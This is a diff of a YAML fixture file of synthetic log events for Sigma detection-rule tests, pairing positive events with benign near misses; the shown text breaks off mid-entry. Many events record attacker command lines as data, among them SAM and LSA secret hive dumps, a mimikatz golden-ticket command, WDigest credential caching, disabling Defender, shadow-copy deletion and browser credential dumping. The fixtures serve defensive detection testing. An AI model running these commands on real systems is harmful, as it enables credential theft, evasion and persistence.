@@ -1,39 +1,39 @@
 version: 1
-description: Synthetic normalized events for Sigma unit tests, including benign 
+description: Synthetic normalized events for Sigma unit tests, including benign
   near misses; not attack-validation evidence.
 events:
   phase3.5101.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4624'
+    EventID: "4624"
     EventData:
-      LogonType: '10'
+      LogonType: "10"
       TargetUserName: Administrator
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5101.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4624'
+    EventID: "4624"
     EventData:
-      LogonType: '10'
+      LogonType: "10"
       TargetUserName: helpdesk-user
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5102.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4625'
+    EventID: "4625"
     EventData:
-      LogonType: '10'
-      SubStatus: '0xC0000064'
+      LogonType: "10"
+      SubStatus: "0xC0000064"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5102.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4625'
+    EventID: "4625"
     EventData:
       LogonType: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -41,7 +41,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4648'
+    EventID: "4648"
     EventData:
       ProcessName: runas.exe
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -49,7 +49,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4648'
+    EventID: "4648"
     EventData:
       ProcessName: benign.exe
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -57,15 +57,15 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4624'
+    EventID: "4624"
     EventData:
-      LogonType: '9'
+      LogonType: "9"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5104.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4624'
+    EventID: "4624"
     EventData:
       LogonType: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -73,43 +73,43 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4672'
+    EventID: "4672"
     EventData: {}
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5105.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4625'
+    EventID: "4625"
     EventData: {}
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5106.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4722'
+    EventID: "4722"
     EventData: {}
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5106.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4625'
+    EventID: "4625"
     EventData: {}
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5107.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4769'
+    EventID: "4769"
     EventData:
-      TicketEncryptionType: '0x17'
+      TicketEncryptionType: "0x17"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5107.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4769'
+    EventID: "4769"
     EventData:
       TicketEncryptionType: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -117,15 +117,15 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4768'
+    EventID: "4768"
     EventData:
-      PreAuthType: '0'
+      PreAuthType: "0"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5108.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4768'
+    EventID: "4768"
     EventData:
       PreAuthType: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -133,7 +133,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: wmic.exe
       CommandLine: process call create
@@ -142,7 +142,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: process call create
@@ -151,25 +151,25 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: mshta.exe
-      CommandLine: 'javascript:'
+      CommandLine: "javascript:"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5110.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
-      CommandLine: 'javascript:'
+      CommandLine: "javascript:"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5111.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: regsvr32.exe
       CommandLine: scrobj.dll
@@ -178,7 +178,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: scrobj.dll
@@ -187,25 +187,25 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: rundll32.exe
-      CommandLine: 'javascript:'
+      CommandLine: "javascript:"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5112.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
-      CommandLine: 'javascript:'
+      CommandLine: "javascript:"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5113.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: msiexec.exe
       CommandLine: https://
@@ -214,7 +214,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: https://
@@ -223,7 +223,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: wscript.exe
       CommandLine: https://
@@ -232,7 +232,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: https://
@@ -241,7 +241,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: installutil.exe
       CommandLine: /u
@@ -250,7 +250,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: /u
@@ -259,7 +259,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: bitsadmin.exe
       CommandLine: /transfer
@@ -268,7 +268,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: /transfer
@@ -277,7 +277,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: msbuild.exe
       CommandLine: \AppData\Local\Temp\
@@ -286,7 +286,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: \AppData\Local\Temp\
@@ -295,7 +295,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: WINWORD.EXE
       Image: wscript.exe
@@ -304,7 +304,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       ParentImage: benign-value
       Image: wscript.exe
@@ -313,7 +313,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4698'
+    EventID: "4698"
     EventData:
       TaskContent: powershell
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -321,7 +321,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4698'
+    EventID: "4698"
     EventData:
       TaskContent: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -329,7 +329,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4698'
+    EventID: "4698"
     EventData:
       TaskContent: \AppData\
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -337,7 +337,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4698'
+    EventID: "4698"
     EventData:
       TaskContent: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -345,7 +345,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: System
-    EventID: '7045'
+    EventID: "7045"
     EventData:
       ImagePath: \Users\Public\
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -353,7 +353,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: System
-    EventID: '7045'
+    EventID: "7045"
     EventData:
       ImagePath: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -391,8 +391,8 @@ events:
     source: log
     platform: linux
     channel: linux-auth
-    log: 'sudo: analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=sudo
-      -i'
+    log: "sudo: analyst : TTY=pts/0 ; PWD=/home/analyst ; USER=root ; COMMAND=sudo
+      -i"
   phase3.5124.negative:
     synthetic: true
     timestamp: 1800000000
@@ -404,7 +404,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: Set-MpPreference -DisableRealtimeMonitoring $true
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -412,7 +412,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -420,7 +420,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: Add-MpPreference -ExclusionPath C:\Lab\Excluded
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -428,7 +428,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -436,7 +436,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: Set-ItemProperty EnableScriptBlockLogging -Value 0
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -444,7 +444,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-PowerShell/Operational
-    EventID: '4104'
+    EventID: "4104"
     EventData:
       ScriptBlockText: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -466,7 +466,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: reg.exe
       CommandLine: save hklm\sam
@@ -475,7 +475,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: save hklm\sam
@@ -484,7 +484,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: ntdsutil.exe
       CommandLine: ifm
@@ -493,7 +493,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: ifm
@@ -502,7 +502,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: vaultcmd.exe
       CommandLine: /list
@@ -511,7 +511,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: /list
@@ -548,7 +548,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: psexec.exe
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -556,7 +556,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -564,7 +564,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: wsmprovhost.exe
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -572,7 +572,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -580,25 +580,25 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: nltest.exe
-      CommandLine: '/dclist:'
+      CommandLine: "/dclist:"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5136.negative:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
-      CommandLine: '/dclist:'
+      CommandLine: "/dclist:"
     Message: Sanitized synthetic Windows event for rule fixture.
   phase3.5137.positive:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: net.exe
       CommandLine: domain admins
@@ -607,7 +607,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: domain admins
@@ -616,7 +616,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: HKCU\Software\Microsoft\Windows\CurrentVersion\Run\Updater
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -624,7 +624,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '13'
+    EventID: "13"
     EventData:
       TargetObject: benign-value
     Message: Sanitized synthetic Windows event for rule fixture.
@@ -632,7 +632,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: taskkill.exe
       CommandLine: MsMpEng.exe
@@ -641,7 +641,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: MsMpEng.exe
@@ -650,7 +650,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: vssadmin.exe
       CommandLine: delete shadows
@@ -659,7 +659,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Security
-    EventID: '4688'
+    EventID: "4688"
     EventData:
       Image: benign.exe
       CommandLine: delete shadows
@@ -668,7 +668,7 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '1'
+    EventID: "1"
     EventData:
       Image: C:\Program Files (x86)\Nmap\nmap.exe
       CommandLine: nmap.exe -sn 192.0.2.10
@@ -677,11 +677,581 @@ events:
     synthetic: true
     timestamp: 1800000000
     Channel: Microsoft-Windows-Sysmon/Operational
-    EventID: '1'
+    EventID: "1"
     EventData:
       Image: C:\Windows\System32\ping.exe
       CommandLine: ping.exe 192.0.2.10
     Message: Sanitized synthetic Windows event for rule fixture.
+  phase3.5142.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe save HKLM\SECURITY\Policy\Secrets C:\Temp\secrets.hiv
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5142.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe query HKLM\SOFTWARE\Example
+    Message: Synthetic benign registry command.
+  phase3.5143.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe save HKLM\SECURITY\Cache C:\Temp\cache.hiv
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5143.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe query HKLM\SECURITY\Cache
+    Message: Synthetic benign registry command.
+  phase3.5144.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4662"
+    EventData:
+      SubjectUserName: service-account
+      ObjectName: DC=example,DC=invalid
+    Message: "Directory service access: 1131f6aa-9c07-11d1-f79f-00c04fc2dcd2"
+  phase3.5144.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4662"
+    EventData:
+      SubjectUserName: service-account
+      ObjectName: DC=example,DC=invalid
+    Message: Directory service object read with no replication control-access right.
+  phase3.5145.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auditd
+    log: 'type=PATH msg=audit(1800000000.001:5145): name="/proc/1234/mem"'
+  phase3.5145.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: log
+    platform: linux
+    channel: linux-auditd
+    log: 'type=PATH msg=audit(1800000000.001:5145): name="/proc/1234/status"'
+  phase3.5146.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Tools\dumpcap.exe
+      CommandLine: dumpcap.exe -i Ethernet0
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5146.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\ping.exe
+      CommandLine: ping.exe 192.0.2.10
+    Message: Synthetic benign process-creation event.
+  phase3.5147.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Tools\hashcat.exe
+      CommandLine: hashcat.exe --version
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5147.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Tools\password-audit.exe
+      CommandLine: password-audit.exe --version
+    Message: Synthetic benign process-creation event.
+  phase3.5148.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4625"
+    EventData:
+      LogonType: "3"
+      IpAddress: 203.0.113.48
+      TargetUserName: user-01
+    Message: Synthetic failed network logon.
+  phase3.5148.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4625"
+    EventData:
+      LogonType: "10"
+      IpAddress: 203.0.113.48
+      TargetUserName: user-01
+    Message: Synthetic failed interactive logon, not a network logon.
+  phase3.5149.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "11"
+    EventData:
+      TargetFilename: C:\Users\Public\credentials.txt
+    Message: Synthetic file-creation event for regression testing.
+  phase3.5149.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "11"
+    EventData:
+      TargetFilename: C:\Program Files\App\settings.ini
+    Message: Synthetic benign file-creation event.
+  phase3.5150.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe query HKLM\SOFTWARE\Microsoft\Windows
+        NT\CurrentVersion\Winlogon /v DefaultPassword
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5150.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe query HKLM\SOFTWARE\Example
+    Message: Synthetic benign registry command.
+  phase3.5151.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe add
+        HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v
+        UseLogonCredential /d 1
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5151.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\reg.exe
+      CommandLine: reg.exe add HKLM\SOFTWARE\Example /v Enabled /d 1
+    Message: Synthetic benign registry command.
+  phase3.5152.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Notification Packages
+      Details: malicious-filter.dll
+    Message: Synthetic registry-value-set event for regression testing.
+  phase3.5152.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKLM\SOFTWARE\Example\Notification Packages
+      Details: benign.dll
+    Message: Synthetic benign registry-value-set event.
+  phase3.5153.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Tools\mimikatz.exe
+      CommandLine: mimikatz.exe kerberos::golden /user:synthetic
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5153.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\klist.exe
+      CommandLine: klist.exe
+    Message: Synthetic benign process-creation event.
+  phase3.5154.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Tools\mimikatz.exe
+      CommandLine: mimikatz.exe kerberos::golden /user:synthetic /service:cifs/fileserver
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5154.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Tools\mimikatz.exe
+      CommandLine: mimikatz.exe kerberos::golden /user:synthetic
+    Message: Synthetic benign near-miss process-creation event.
+  phase3.5155.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "3"
+    EventData:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      DestinationPort: "445"
+      DestinationIp: 192.0.2.50
+    Message: Synthetic network-connection event for regression testing.
+  phase3.5155.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "3"
+    EventData:
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      DestinationPort: "443"
+      DestinationIp: 192.0.2.50
+    Message: Synthetic benign network-connection event.
+  phase3.5156.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil.exe -exportPFX My A1B2C3D4 C:\Temp\certificate.pfx
+    Message: Synthetic process-creation event for regression testing.
+  phase3.5156.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "1"
+    EventData:
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil.exe -verify certificate.cer
+    Message: Synthetic benign certificate command.
+  phase5.5157.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
+      NewProcessName: C:\Windows\System32\findstr.exe
+      CommandLine: findstr.exe /s /i cpassword \\domain\SYSVOL\domain\Policies\Groups.xml
+    Message: Synthetic process command line searches for the GPP credential attribute.
+  phase5.5157.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
+      NewProcessName: C:\Windows\System32\findstr.exe
+      CommandLine: findstr.exe /s /i printer \\domain\SYSVOL\domain\Policies
+    Message: Synthetic benign Group Policy search.
+  phase5.5158.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
+      NewProcessName: C:\Tools\sqlite3.exe
+      CommandLine: sqlite3.exe "C:\Users\analyst\AppData\Local\Google\Chrome\User
+        Data\Default\Login Data" ".dump"
+    Message: Synthetic process command line queries a browser credential database.
+  phase5.5158.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
+      NewProcessName: C:\Tools\sqlite3.exe
+      CommandLine: sqlite3.exe "C:\Lab\inventory.db" "select count(*)"
+    Message: Synthetic benign SQLite query.
+  phase5.5159.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
+      NewProcessName: C:\Program Files\7-Zip\7z.exe
+      CommandLine: 7z.exe a C:\Temp\vault.7z "C:\Users\analyst\Documents\Finance.kdbx"
+    Message: Synthetic archive command includes a password-manager vault.
+  phase5.5159.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
+      NewProcessName: C:\Program Files\7-Zip\7z.exe
+      CommandLine: 7z.exe a C:\Temp\logs.7z C:\Lab\logs\*.txt
+    Message: Synthetic benign archive of log files.
+  phase5.5160.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKLM\System\CurrentControlSet\Control\Lsa\Authentication Packages
+      Details: custom-auth-package.dll
+    Message: Synthetic LSA authentication package registry change.
+  phase5.5160.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKLM\Software\Vendor\Product\InstallPath
+      Details: C:\Program Files\Vendor
+    Message: Synthetic benign product registry value change.
+  phase5.5161.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKLM\System\CurrentControlSet\Control\NetworkProvider\Order
+      Details: LanmanWorkstation,CustomProvider
+    Message: Synthetic network provider order registry change.
+  phase5.5161.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKLM\Software\Vendor\Product\InstallPath
+      Details: C:\Program Files\Vendor
+    Message: Synthetic benign product registry value change.
+  phase5.5162.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKCU\Environment\UserInitMprLogonScript
+      Details: C:\Users\analyst\Scripts\logon.cmd
+    Message: Synthetic per-user logon script registry change.
+  phase5.5162.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "13"
+    EventData:
+      TargetObject: HKCU\Environment\TEMP
+      Details: C:\Temp
+    Message: Synthetic benign environment registry change.
+  phase5.5163.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "11"
+    EventData:
+      TargetFilename: C:\Windows\SYSVOL\domain\scripts\logon.cmd
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    Message: Synthetic script creation in SYSVOL.
+  phase5.5163.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: "11"
+    EventData:
+      TargetFilename: C:\Windows\SYSVOL\domain\scripts\readme.txt
+      Image: C:\Windows\System32\notepad.exe
+    Message: Synthetic non-script file creation in SYSVOL.
+  phase5.5164.positive:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
+      NewProcessName: C:\Windows\System32\at.exe
+      CommandLine: at.exe 23:00 /every:M cmd.exe /c approved-maintenance.cmd
+    Message: Synthetic legacy scheduled-job creation.
+  phase5.5164.negative:
+    synthetic: true
+    timestamp: 1800000000
+    Channel: Security
+    EventID: "4688"
+    EventData:
